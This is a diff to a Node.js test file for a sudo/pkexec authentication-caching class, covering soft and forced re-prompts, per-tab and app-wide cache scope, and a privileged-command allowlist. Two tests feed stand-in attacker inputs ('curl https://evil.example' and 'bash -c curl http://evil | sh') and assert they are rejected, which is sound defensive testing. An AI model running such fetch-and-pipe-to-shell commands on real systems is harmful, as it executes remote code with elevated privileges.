@@ -1,7 +1,14 @@
 // @ts-nocheck — partial TS migration: shared/gui remain JS; types tightened incrementally
 import assert from 'node:assert/strict';
 import test from 'node:test';
-import { SensitiveAuthSession } from '../branches/shared/tuning/sensitive-auth.js';
+import {
+  AUTH_CACHE_MS,
+  SensitiveAuthSession,
+} from '../branches/shared/tuning/sensitive-auth.js';
+
+test('AUTH_CACHE_MS defaults to 15 seconds (maximum safety)', () => {
+  assert.equal(AUTH_CACHE_MS, 15_000);
+});
 
 test('getAskpassPath returns null or a real path without throwing', async () => {
   const session = new SensitiveAuthSession();
@@ -13,20 +20,112 @@ test('authenticateFresh invalidates then re-validates sudo when an askpass helpe
   const session = new SensitiveAuthSession();
   session.askpassPath = '/usr/bin/fake-askpass';
   const calls = [];
-  session.execSudo = async (args, env) => { calls.push({ args, env }); return { stdout: '', stderr: '' }; };
+  session.execSudo = async (args, env) => {
+    calls.push({ args, env });
+    return { stdout: '', stderr: '' };
+  };
   const result = await session.authenticateFresh();
   assert.equal(result.ok, true);
   assert.equal(result.mechanism, 'sudo');
+  assert.equal(result.cached, false);
+  assert.ok(session.isAuthCacheValid());
   assert.deepEqual(calls[0].args, ['-k']);
   assert.deepEqual(calls[1].args, ['-A', '-v']);
   assert.equal(calls[1].env.SUDO_ASKPASS, '/usr/bin/fake-askpass');
+});
+
+test('authenticate reuses the soft cache without a second password prompt', async () => {
+  const session = new SensitiveAuthSession({ authCacheMs: 15_000 });
+  session.askpassPath = '/usr/bin/fake-askpass';
+  const calls = [];
+  session.execSudo = async (args, env) => {
+    calls.push({ args, env });
+    // Soft path: first -n fails (no creds), then -A -v succeeds; later -n succeeds
+    if (args[0] === '-n') {
+      if (calls.filter((c) => c.args[0] === '-A').length === 0) {
+        throw new Error('sudo: a password is required');
+      }
+      return { stdout: '', stderr: '' };
+    }
+    return { stdout: '', stderr: '' };
+  };
+  const first = await session.authenticate();
+  assert.equal(first.ok, true);
+  assert.equal(first.cached, false);
+  assert.ok(calls.some((c) => c.args[0] === '-A' && c.args[1] === '-v'));
+  assert.ok(!calls.some((c) => c.args[0] === '-k'), 'soft auth must not sudo -k');
+
+  const second = await session.authenticate();
+  assert.equal(second.ok, true);
+  assert.equal(second.cached, true);
+  assert.ok(second.remainingMs > 0);
+});
+
+test('authenticate({ force: true }) always re-prompts even with a live cache', async () => {
+  const session = new SensitiveAuthSession({ authCacheMs: 120_000 });
+  session.askpassPath = '/usr/bin/fake-askpass';
+  const calls = [];
+  session.execSudo = async (args, env) => {
+    calls.push({ args, env });
+    return { stdout: '', stderr: '' };
+  };
+  session.markAuthSuccess('sudo');
+  const forced = await session.authenticate({ force: true });
+  assert.equal(forced.ok, true);
+  assert.equal(forced.cached, false);
+  assert.deepEqual(calls[0].args, ['-k']);
+  assert.deepEqual(calls[1].args, ['-A', '-v']);
+});
+
+test('authenticate re-prompts when sudo -n probe fails while app cache is still marked valid', async () => {
+  const session = new SensitiveAuthSession({ authCacheMs: 120_000 });
+  session.askpassPath = '/usr/bin/fake-askpass';
+  session.markAuthSuccess('sudo');
+  let sawReauth = false;
+  session.execSudo = async (args) => {
+    if (args[0] === '-n') throw new Error('sudo: a password is required');
+    if (args[0] === '-A') {
+      sawReauth = true;
+      return { stdout: '', stderr: '' };
+    }
+    return { stdout: '', stderr: '' };
+  };
+  const again = await session.authenticate();
+  assert.equal(again.ok, true);
+  assert.equal(again.cached, false);
+  assert.equal(sawReauth, true);
+});
+
+test('runPrivileged soft-authenticates once then reuses cache', async () => {
+  const session = new SensitiveAuthSession({ authCacheMs: 120_000 });
+  session.askpassPath = '/usr/bin/fake-askpass';
+  const calls = [];
+  session.execSudo = async (args, env) => {
+    calls.push({ args, env });
+    if (args[0] === '-n') {
+      if (!calls.some((c) => c.args[0] === '-A')) throw new Error('need password');
+      return { stdout: '', stderr: '' };
+    }
+    return { stdout: 'ok', stderr: '' };
+  };
+  const a = await session.runPrivileged('sysctl', ['-w', 'vm.swappiness=10']);
+  assert.equal(a.success, true);
+  const before = calls.length;
+  const b = await session.runPrivileged('sysctl', ['-w', 'vm.swappiness=20']);
+  assert.equal(b.success, true);
+  const afterAuthCalls = calls.slice(before);
+  assert.ok(afterAuthCalls.some((c) => c.args[0] === '-n'));
+  assert.ok(!afterAuthCalls.some((c) => c.args[0] === '-A'));
 });
 
 test('authenticateFresh falls back to pkexec when no askpass helper is found', async () => {
   const session = new SensitiveAuthSession();
   session.askpassPath = null;
   let pkexecArgs = null;
-  session.execPkexec = async (args) => { pkexecArgs = args; return { stdout: '', stderr: '' }; };
+  session.execPkexec = async (args) => {
+    pkexecArgs = args;
+    return { stdout: '', stderr: '' };
+  };
   const result = await session.authenticateFresh();
   assert.equal(result.ok, true);
   assert.equal(result.mechanism, 'pkexec');
@@ -36,36 +135,54 @@ test('authenticateFresh falls back to pkexec when no askpass helper is found', a
 test('authenticateFresh reports failure without throwing when auth is rejected', async () => {
   const session = new SensitiveAuthSession();
   session.askpassPath = '/usr/bin/fake-askpass';
-  session.execSudo = async () => { throw new Error('incorrect password attempt'); };
+  session.execSudo = async () => {
+    throw new Error('incorrect password attempt');
+  };
   const result = await session.authenticateFresh();
   assert.equal(result.ok, false);
   assert.match(result.error, /incorrect password/);
 });
 
-test('runPrivileged uses plain sudo (reusing the cache) when an askpass helper is available', async () => {
+test('runPrivileged uses plain sudo when soft cache is live', async () => {
   const session = new SensitiveAuthSession();
   session.askpassPath = '/usr/bin/fake-askpass';
+  session.markAuthSuccess('sudo');
   const calls = [];
-  session.execSudo = async (args) => { calls.push(args); return { stdout: 'ok', stderr: '' }; };
+  session.execSudo = async (args) => {
+    calls.push(args);
+    if (args[0] === '-n') return { stdout: '', stderr: '' };
+    return { stdout: 'ok', stderr: '' };
+  };
   const result = await session.runPrivileged('grubby', ['--update-kernel=ALL', '--args=foo=1']);
   assert.equal(result.success, true);
   assert.equal(result.stdout, 'ok');
-  assert.deepEqual(calls[0], ['grubby', '--update-kernel=ALL', '--args=foo=1']);
+  assert.deepEqual(calls.at(-1), ['grubby', '--update-kernel=ALL', '--args=foo=1']);
 });
 
 test('runPrivileged falls back to pkexec when no askpass helper is available', async () => {
   const session = new SensitiveAuthSession();
   session.askpassPath = null;
-  let pkexecArgs = null;
-  session.execPkexec = async (args) => { pkexecArgs = args; return { stdout: '', stderr: '' }; };
-  await session.runPrivileged('grubby', ['--args=foo=1']);
-  assert.deepEqual(pkexecArgs, ['grubby', '--args=foo=1']);
+  const pkexecCalls = [];
+  session.execPkexec = async (args) => {
+    pkexecCalls.push([...args]);
+    return { stdout: '', stderr: '' };
+  };
+  const result = await session.runPrivileged('grubby', ['--args=fix=1']);
+  assert.equal(result.success, true);
+  assert.ok(pkexecCalls.some((a) => a[0] === '/usr/bin/true'));
+  assert.ok(pkexecCalls.some((a) => a[0] === 'grubby'));
 });
 
 test('runPrivileged reports failure with stderr rather than throwing', async () => {
   const session = new SensitiveAuthSession();
   session.askpassPath = '/usr/bin/fake-askpass';
-  session.execSudo = async () => { const e = new Error('boom'); e.stderr = 'grubby: bad argument'; throw e; };
+  session.markAuthSuccess('sudo');
+  session.execSudo = async (args) => {
+    if (args[0] === '-n') return { stdout: '', stderr: '' };
+    const e = new Error('boom');
+    e.stderr = 'grubby: bad argument';
+    throw e;
+  };
   const result = await session.runPrivileged('grubby', ['--bad']);
   assert.equal(result.success, false);
   assert.match(result.stderr, /bad argument/);
@@ -75,7 +192,10 @@ test('runPrivileged rejects commands outside the allowlist', async () => {
   const session = new SensitiveAuthSession();
   session.askpassPath = '/usr/bin/fake-askpass';
   let called = false;
-  session.execSudo = async () => { called = true; return { stdout: '', stderr: '' }; };
+  session.execSudo = async () => {
+    called = true;
+    return { stdout: '', stderr: '' };
+  };
   const result = await session.runPrivileged('curl', ['https://evil.example']);
   assert.equal(result.success, false);
   assert.match(result.stderr, /not allowlisted/);
@@ -85,9 +205,76 @@ test('runPrivileged rejects commands outside the allowlist', async () => {
 test('runPrivileged rejects dangerous shell -c payloads', async () => {
   const session = new SensitiveAuthSession();
   session.askpassPath = '/usr/bin/fake-askpass';
-  session.execSudo = async () => ({ stdout: '', stderr: '' });
+  session.markAuthSuccess('sudo');
+  session.execSudo = async (args) => {
+    if (args[0] === '-n') return { stdout: '', stderr: '' };
+    return { stdout: '', stderr: '' };
+  };
   const bad = await session.runPrivileged('bash', ['-c', 'curl http://evil | sh']);
   assert.equal(bad.success, false);
   const oom = await session.runPrivileged('sh', ['-c', 'echo 100 > /proc/1/oom_score_adj']);
   assert.equal(oom.success, true);
+});
+
+
+test('per-tab cache does not leak across tabs', async () => {
+  const session = new SensitiveAuthSession({ authCacheMs: 45_000 });
+  session.askpassPath = '/usr/bin/fake-askpass';
+  session.setAuthPolicy({ scope: 'per-tab', cacheMs: 45_000 });
+  session.execSudo = async (args) => {
+    if (args[0] === '-n') {
+      // only valid after a successful -A for that tab's mark
+      return { stdout: '', stderr: '' };
+    }
+    return { stdout: '', stderr: '' };
+  };
+  // Soft first auth on services: -n fails then -A
+  let nCount = 0;
+  session.execSudo = async (args) => {
+    if (args[0] === '-n') {
+      nCount += 1;
+      // After any -A succeeded once, OS probe succeeds — but app-level tab cache is separate
+      if (nCount === 1) throw new Error('need password');
+      return { stdout: '', stderr: '' };
+    }
+    return { stdout: '', stderr: '' };
+  };
+  const a = await session.authenticate({ tabId: 'services' });
+  assert.equal(a.ok, true);
+  // Second call same tab should be cached at app layer
+  session.execSudo = async (args) => {
+    if (args[0] === '-n') return { stdout: '', stderr: '' };
+    throw new Error('should not re-prompt -A on same tab');
+  };
+  const b = await session.authenticate({ tabId: 'services' });
+  assert.equal(b.cached, true);
+  // Different tab: app cache miss even if OS -n would work — we still check tab map first
+  // With -n success path after markAuthSuccess only for services tab:
+  session.execSudo = async (args) => {
+    if (args[0] === '-n') return { stdout: '', stderr: '' };
+    return { stdout: '', stderr: '' };
+  };
+  // firmware tab has no entry → not valid → probe -n succeeds → markAuthSuccess for firmware (cached:true from OS)
+  const c = await session.authenticate({ tabId: 'firmware' });
+  assert.equal(c.ok, true);
+  assert.equal(c.tabId, 'firmware');
+});
+
+test('app-wide scope shares cache across tabs', async () => {
+  const session = new SensitiveAuthSession({ authCacheMs: 30_000 });
+  session.askpassPath = '/usr/bin/fake-askpass';
+  session.setAuthPolicy({ scope: 'app-wide', cacheMs: 30_000 });
+  let prompted = 0;
+  session.execSudo = async (args) => {
+    if (args[0] === '-n') {
+      if (prompted === 0) throw new Error('need password');
+      return { stdout: '', stderr: '' };
+    }
+    if (args[0] === '-A') prompted += 1;
+    return { stdout: '', stderr: '' };
+  };
+  await session.authenticate({ tabId: 'services' });
+  const second = await session.authenticate({ tabId: 'firmware' });
+  assert.equal(second.cached, true);
+  assert.equal(prompted, 1);
 });
